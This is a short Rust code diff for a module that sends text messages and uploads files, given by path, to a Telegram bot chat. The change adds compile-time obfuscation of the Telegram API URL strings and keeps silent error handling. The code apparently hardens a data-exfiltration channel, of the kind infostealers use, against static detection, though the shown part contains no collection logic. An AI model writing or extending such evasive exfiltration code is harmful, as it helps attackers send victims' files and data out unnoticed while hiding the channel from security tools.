@@ -1,8 +1,11 @@
 use reqwest::blocking::{Client, multipart};
+use obfstr::obfstr;
 use crate::config;
 
 pub fn send_message(client: &Client, text: &str) {
-    let url = format!("https://api.telegram.org/bot{}/sendMessage", config::bot_token());
+    let base = obfstr!("https://api.telegram.org/bot").to_string();
+    let token = config::bot_token();
+    let url = base + &token + obfstr!("/sendMessage");
     let chat = config::chat_id();
     let _ = client.post(&url)
         .form(&[("chat_id", chat.as_str()), ("text", text), ("parse_mode", "HTML")])
@@ -10,10 +13,13 @@ pub fn send_message(client: &Client, text: &str) {
 }
 
 pub fn send_file(client: &Client, path: &str) {
-    let url = format!("https://api.telegram.org/bot{}/sendDocument", config::bot_token());
+    let base = obfstr!("https://api.telegram.org/bot").to_string();
+    let token = config::bot_token();
+    let url = base + &token + obfstr!("/sendDocument");
+    let chat = config::chat_id();
     if let Ok(part) = multipart::Part::file(path) {
         let form = multipart::Form::new()
-            .text("chat_id", config::chat_id())
+            .text("chat_id", chat)
             .part("document", part);
         let _ = client.post(&url).multipart(form).send();
     }
